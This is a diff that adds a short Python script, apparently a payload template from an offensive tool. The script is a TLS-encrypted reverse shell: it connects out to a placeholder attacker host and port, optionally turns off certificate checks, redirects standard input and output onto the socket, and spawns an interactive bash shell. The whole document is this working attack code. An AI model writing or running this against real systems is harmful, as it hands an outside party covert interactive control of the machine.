@@ -1,0 +1,15 @@
+#!/usr/bin/env python3
+import os
+import pty
+import socket
+import ssl
+
+ctx = ssl.create_default_context(cafile="{{CA_FILE}}" or None)
+if "{{VERIFY}}" != "true":
+    ctx.check_hostname = False
+    ctx.verify_mode = ssl.CERT_NONE
+raw = socket.create_connection(("{{LHOST}}", {{LPORT}}))
+s = ctx.wrap_socket(raw, server_hostname="{{LHOST}}")
+for fd in (0, 1, 2):
+    os.dup2(s.fileno(), fd)
+pty.spawn("/bin/bash")
